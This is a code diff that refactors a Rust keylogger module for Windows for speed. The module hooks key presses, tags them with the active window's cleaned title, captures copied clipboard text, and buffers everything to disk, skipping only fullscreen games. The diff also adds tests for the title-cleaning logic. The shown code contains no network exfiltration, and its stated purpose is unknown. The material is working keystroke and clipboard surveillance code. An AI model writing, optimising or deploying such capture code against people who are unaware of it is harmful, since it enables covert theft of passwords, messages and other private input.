@@ -5,11 +5,11 @@ use crate::utils::{self, log_message};
 use chrono::Local;
 use regex::Regex;
 use std::io::Write;
-use std::sync::{Mutex, OnceLock};
+use std::sync::{Arc, Mutex, OnceLock};
 use std::time::{Duration, Instant};
 use windows_sys::Win32::Foundation::{CloseHandle, LPARAM, LRESULT, RECT, WPARAM};
 use windows_sys::Win32::System::DataExchange::{
-    CloseClipboard, GetClipboardData, OpenClipboard,
+    CloseClipboard, GetClipboardData, GetClipboardSequenceNumber, OpenClipboard,
 };
 use windows_sys::Win32::System::Memory::{GlobalLock, GlobalUnlock};
 use windows_sys::Win32::System::Threading::{OpenProcess, QueryFullProcessImageNameW};
@@ -214,26 +214,74 @@ fn numpad_token(vk: u32) -> Option<&'static str> {
 // Active window info
 // ---------------------------------------------------------------------------
 
-pub fn get_active_window_cached() -> (String, String, bool) {
+/// Everything the keylogger needs to know about the foreground window. All the string
+/// parsing (`app.exe - Title` → `Title`, lowercase process name, …) is done once per
+/// cache refresh instead of on every keystroke, where it used to allocate 4–6 Strings
+/// per key press.
+pub struct WindowSnapshot {
+    /// Header shown in the keylog when the foreground window changes.
+    pub display_title: String,
+    /// Fullscreen game / presentation mode – keystrokes are dropped.
+    pub is_game: bool,
+}
+
+pub fn get_active_window_cached() -> Arc<WindowSnapshot> {
     let now = Instant::now();
     // One lock for read + refresh: only the keylog hook thread calls this, so holding
     // it across the lookup keeps the cache consistent and saves a second lock.
     let mut cache = globals::g().window_cache.lock().unwrap();
-    if let Some((ts, val)) = &*cache {
+    if let Some((ts, snap)) = &*cache {
         if now.duration_since(*ts) < Duration::from_millis(1000) {
-            return val.clone();
+            // Arc clone: nothing is allocated on the keystroke path.
+            return Arc::clone(snap);
         }
     }
-    let value = get_active_window_info();
-    *cache = Some((now, value.clone()));
-    value
+    let snap = Arc::new(get_active_window_info());
+    *cache = Some((now, Arc::clone(&snap)));
+    snap
 }
 
-fn get_active_window_info() -> (String, String, bool) {
+/// Title used as the keylog header: strips the `app.exe - ` / `app | ` prefix that
+/// browsers and editors put in front of the document, falling back to the process name.
+fn display_title_for(proc_name: &str, title: &str) -> String {
+    let mut clean_title = title.trim().to_string();
+    let proc_base = proc_name.to_lowercase().replace(".exe", "");
+    if clean_title.contains(" | ") {
+        let mut parts = clean_title.splitn(2, " | ");
+        let first = parts.next().unwrap_or("").to_string();
+        let rest = parts.next().unwrap_or("").to_string();
+        let first_l = first.to_lowercase();
+        if first_l.ends_with(".exe") || (!proc_name.is_empty() && first_l == proc_base) {
+            clean_title = rest.trim().to_string();
+        }
+    } else if clean_title.contains(" - ")
+        && !proc_base.is_empty()
+        && clean_title
+            .to_lowercase()
+            .starts_with(&format!("{} - ", proc_base))
+    {
+        if let Some(idx) = clean_title.find(" - ") {
+            clean_title = clean_title[idx + 3..].trim().to_string();
+        }
+    }
+
+    if !clean_title.is_empty() {
+        clean_title
+    } else if proc_name.to_lowercase().ends_with(".exe") && proc_name.len() >= 4 {
+        proc_name[..proc_name.len() - 4].to_string()
+    } else {
+        proc_name.to_string()
+    }
+}
+
+fn get_active_window_info() -> WindowSnapshot {
     unsafe {
         let hwnd = GetForegroundWindow();
         if hwnd.is_null() {
-            return (String::new(), String::new(), false);
+            return WindowSnapshot {
+                display_title: String::new(),
+                is_game: false,
+            };
         }
         let mut title = String::new();
         let len = GetWindowTextLengthW(hwnd);
@@ -292,7 +340,10 @@ fn get_active_window_info() -> (String, String, bool) {
                 }
             }
         }
-        (proc_name, title, is_game)
+        WindowSnapshot {
+            display_title: display_title_for(&proc_name, &title),
+            is_game,
+        }
     }
 }
 
@@ -330,28 +381,33 @@ fn check_clipboard_async() {
     if globals::is_paused() {
         return;
     }
+    // Fast path: `GetClipboardSequenceNumber` only advances when the clipboard content
+    // changes, so an unchanged number means the 250 ms delay and
+    // OpenClipboard/GetClipboardData would just return the same text again.
+    if unsafe { GetClipboardSequenceNumber() } == globals::clipboard_seq() {
+        return;
+    }
     std::thread::sleep(Duration::from_millis(250));
     let content = get_clipboard();
+    // Sampled after reading so a copy made during the 250 ms delay is not missed.
+    globals::set_clipboard_seq(unsafe { GetClipboardSequenceNumber() });
     if content.is_empty() {
         return;
     }
-    let last = globals::g().last_clipboard.lock().unwrap().clone();
-    if content == last {
+    let len = content.chars().count();
+    if len > 500 {
         return;
     }
-    if content.chars().count() > 500 {
-        return;
+    {
+        let mut last = globals::g().last_clipboard.lock().unwrap();
+        if content == *last {
+            return;
+        }
+        *last = content.clone();
     }
-    *globals::g().last_clipboard.lock().unwrap() = content.clone();
     let stamp = Local::now().format("%H:%M:%S").to_string();
-    buffer_keylog_text(&format!(
-        "\n\n[CLIPBOARD COPIED - {}]\n{}\n\n",
-        stamp, content
-    ));
-    log_message(&format!(
-        "Clipboard captured: {} characters",
-        content.chars().count()
-    ));
+    buffer_keylog_parts(&["\n\n[CLIPBOARD COPIED - ", &stamp, "]\n", &content, "\n\n"]);
+    log_message(&format!("Clipboard captured: {} characters", len));
 }
 
 /// Single clipboard worker. Checking used to spawn a brand new thread on every Ctrl
@@ -389,36 +445,37 @@ pub fn on_press(vk: u32, scan: u32) {
         return;
     }
 
-    let mut key_str: String = match special_key_name(vk) {
-        Some(name) => name.to_string(),
+    // A typed character is encoded into this stack buffer, and every other key name is
+    // a `&'static str`, so the hook path below allocates nothing at all – only a
+    // window-title change does (see write_keylog).
+    let mut one = [0u8; 4];
+    let raw: &str = match special_key_name(vk) {
+        Some(name) => name,
         None => match vk_to_char(vk, scan) {
-            Some(c) => c.to_string(),
+            Some(c) => c.encode_utf8(&mut one),
             None => match numpad_token(vk) {
-                Some(tok) => tok.to_string(),
+                Some(tok) => tok,
                 None => return,
             },
         },
     };
 
     // Ignore non-ASCII characters (Vietnamese accented characters / Unicode)
-    if key_str.chars().count() == 1 {
-        let code = key_str.chars().next().unwrap() as u32;
-        if code >= 128 {
-            return;
-        }
+    if !raw.is_ascii() && raw.chars().count() == 1 {
+        return;
     }
 
-    if key_str == "Key.ctrl_l" || key_str == "Key.ctrl_r" || key_str == "Key.ctrl" {
+    if matches!(raw, "Key.ctrl_l" | "Key.ctrl_r" | "Key.ctrl") {
         // Only the clipboard check needs the window info here (kept from the old
         // "no clipboard capture while a game is fullscreen" behaviour).
-        if !get_active_window_cached().2 {
+        if !get_active_window_cached().is_game {
             schedule_clipboard_check();
         }
         return;
     }
 
     if matches!(
-        key_str.as_str(),
+        raw,
         "Key.esc"
             | "Key.caps_lock"
             | "Key.shift"
@@ -435,17 +492,17 @@ pub fn on_press(vk: u32, scan: u32) {
         return;
     }
 
-    key_str = match key_str.as_str() {
-        "Key.enter" => "[enter]".to_string(),
-        "Key.space" => "[space]".to_string(),
-        "Key.tab" => "[tab]".to_string(),
-        "Key.backspace" => "[⌫]".to_string(),
-        "Key.end" => "[end]".to_string(),
-        "Key.delete" => "[delete]".to_string(),
-        "Key.print_screen" => "[print_screen]".to_string(),
+    let key_str: &str = match raw {
+        "Key.enter" => "[enter]",
+        "Key.space" => "[space]",
+        "Key.tab" => "[tab]",
+        "Key.backspace" => "[⌫]",
+        "Key.end" => "[end]",
+        "Key.delete" => "[delete]",
+        "Key.print_screen" => "[print_screen]",
         "\u{3}" | "\\x03" | "\u{16}" | "\\x16" | "\u{1a}" | "\\x1a" | "\u{1}" | "\\x01"
         | "\u{18}" | "\\x18" => return,
-        other => other.to_string(),
+        other => other,
     };
 
     if key_str.starts_with("Key.") {
@@ -454,62 +511,38 @@ pub fn on_press(vk: u32, scan: u32) {
 
     if key_str.chars().count() == 1 {
         let code = key_str.chars().next().unwrap() as u32;
-        if code < 32 && !matches!(key_str.as_str(), "\n" | "\r" | "\t") {
+        if code < 32 && !matches!(key_str, "\n" | "\r" | "\t") {
             return;
         }
     }
 
     // Only keystrokes that are really written pay for the active-window lookup
     // (GetForegroundWindow + OpenProcess + notification state, cached for 1s).
-    let (proc_name, title, is_game) = get_active_window_cached();
-    if is_game {
+    let snap = get_active_window_cached();
+    if snap.is_game {
         return;
     }
-    write_keylog(&proc_name, &title, &key_str);
+    write_keylog(&snap, key_str);
 }
 
-fn write_keylog(proc_name: &str, title: &str, key_str: &str) {
-    let mut header_text = String::new();
-    let mut clean_title = title.trim().to_string();
-    let proc_base = proc_name.to_lowercase().replace(".exe", "");
-    if clean_title.contains(" | ") {
-        let mut parts = clean_title.splitn(2, " | ");
-        let first = parts.next().unwrap_or("").to_string();
-        let rest = parts.next().unwrap_or("").to_string();
-        let first_l = first.to_lowercase();
-        if first_l.ends_with(".exe") || (!proc_name.is_empty() && first_l == proc_base) {
-            clean_title = rest.trim().to_string();
-        }
-    } else if clean_title.contains(" - ")
-        && !proc_base.is_empty()
-        && clean_title
-            .to_lowercase()
-            .starts_with(&format!("{} - ", proc_base))
-    {
-        if let Some(idx) = clean_title.find(" - ") {
-            clean_title = clean_title[idx + 3..].trim().to_string();
-        }
-    }
-
-    let display_title = if !clean_title.is_empty() {
-        clean_title
-    } else if proc_name.to_lowercase().ends_with(".exe") && proc_name.len() >= 4 {
-        proc_name[..proc_name.len() - 4].to_string()
-    } else {
-        proc_name.to_string()
-    };
-
-    if !display_title.is_empty() {
+fn write_keylog(snap: &WindowSnapshot, key_str: &str) {
+    // A new header is only emitted when the foreground window actually changed.
+    let mut new_window = false;
+    if !snap.display_title.is_empty() {
         let mut last = globals::g().last_window.lock().unwrap();
-        if *last != display_title {
-            *last = display_title.clone();
-            header_text = format!("\n\n[{}]\n", display_title);
+        if *last != snap.display_title {
+            *last = snap.display_title.clone();
+            new_window = true;
         }
     }
 
-    // Staged in RAM and written to disk in batches (see buffer_keylog_text).
-    header_text.push_str(key_str);
-    buffer_keylog_text(&header_text);
+    // Staged in RAM and written to disk in batches (see buffer_keylog_parts) – the
+    // pieces are appended straight to the buffer, so no String is built per keystroke.
+    if new_window {
+        buffer_keylog_parts(&["\n\n[", &snap.display_title, "]\n", key_str]);
+    } else {
+        buffer_keylog_parts(&[key_str]);
+    }
 }
 
 // ---------------------------------------------------------------------------
@@ -543,11 +576,21 @@ fn keylog_buf() -> &'static Mutex<KeylogBuf> {
 
 /// Append text to the RAM buffer and write it to disk when the size/time threshold
 /// is reached. Starts the background flusher so text is not held in RAM forever
-/// when the user stops typing.
+/// when the user stops typing. Test helper: production code appends pieces through
+/// [`buffer_keylog_parts`].
+#[cfg(test)]
 fn buffer_keylog_text(text: &str) {
+    buffer_keylog_parts(&[text]);
+}
+
+/// Appends the pieces one after another without building an intermediate `String`
+/// (the hook calls this on every keystroke).
+fn buffer_keylog_parts(parts: &[&str]) {
     ensure_flusher();
     let mut buf = keylog_buf().lock().unwrap();
-    buf.data.extend_from_slice(text.as_bytes());
+    for part in parts {
+        buf.data.extend_from_slice(part.as_bytes());
+    }
     let due =
         buf.data.len() >= KEYLOG_FLUSH_BYTES || buf.last_flush.elapsed() >= KEYLOG_FLUSH_INTERVAL;
     if due {
@@ -730,7 +773,27 @@ mod tests {
 
         // Nothing left for the next flush.
         assert_eq!(take_keylog_text(), "");
+
+        // The hook appends header + key as separate pieces (no String per keystroke):
+        // the result must be exactly the concatenation.
+        buffer_keylog_parts(&["\n\n[", "title", "]\n", "x"]);
+        assert_eq!(take_keylog_text(), "\n\n[title]\nx");
         let _ = std::fs::remove_file(utils::keylog_buffer_path());
+    }
+
+    #[test]
+    fn window_title_header_is_cleaned_like_before() {
+        // "chrome - Document" loses the process prefix ...
+        assert_eq!(display_title_for("chrome.exe", "chrome - Document"), "Document");
+        // ... "explorer.exe | Documents" keeps the file-manager style prefix removal ...
+        assert_eq!(display_title_for("explorer.exe", "explorer.exe | Documents"), "Documents");
+        // ... and a plain title is kept as-is (trimmed).
+        assert_eq!(
+            display_title_for("notepad.exe", "  notes.txt - Notepad  "),
+            "notes.txt - Notepad"
+        );
+        // No title at all → the process name without ".exe" is the header.
+        assert_eq!(display_title_for("notepad.exe", ""), "notepad");
     }
 }
 
